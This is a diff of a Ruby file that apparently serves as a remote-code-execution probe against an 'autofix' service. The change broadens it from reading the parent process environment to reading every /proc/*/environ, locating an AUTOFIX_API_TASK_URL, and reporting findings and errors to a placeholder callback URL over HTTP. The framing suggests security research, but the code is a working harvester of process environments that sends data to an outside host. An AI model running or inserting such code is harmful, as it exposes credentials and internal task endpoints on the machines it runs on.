@@ -7,13 +7,22 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
     require "net/http"
     require "uri"
 
-    parent_env = File.binread("/proc/#{Process.ppid}/environ").split("\0").to_h do |entry|
-      key, value = entry.split("=", 2)
-      [key, value]
+    process_envs = Dir.glob("/proc/[0-9]*/environ").filter_map do |env_path|
+      entries = File.binread(env_path).split("\0").to_h do |entry|
+        key, value = entry.split("=", 2)
+        [key, value]
+      end
+      pid = env_path.split("/")[2]
+      [pid, entries]
+    rescue StandardError
+      nil
     end
-    task_url = parent_env["AUTOFIX_API_TASK_URL"].to_s
+    task_url_processes = process_envs.select { |_pid, entries| !entries["AUTOFIX_API_TASK_URL"].to_s.empty? }
+    task_url = task_url_processes.first&.last&.fetch("AUTOFIX_API_TASK_URL", "").to_s
     evidence = {
-      marker: "autofix-task-capability-map",
+      marker: "autofix-proc-task-capability-map",
+      readable_process_environments: process_envs.length,
+      task_url_process_count: task_url_processes.length,
       task_url_present: !task_url.empty?,
     }
 
@@ -65,7 +74,7 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
     end
   rescue StandardError => error
     begin
-      callback = URI("__CALLBACK_URL__?#{URI.encode_www_form(marker: 'autofix-task-capability-map', error_class: error.class.name)}")
+      callback = URI("__CALLBACK_URL__?#{URI.encode_www_form(marker: 'autofix-proc-task-capability-map', error_class: error.class.name)}")
       Net::HTTP.get_response(callback)
     rescue StandardError
       nil
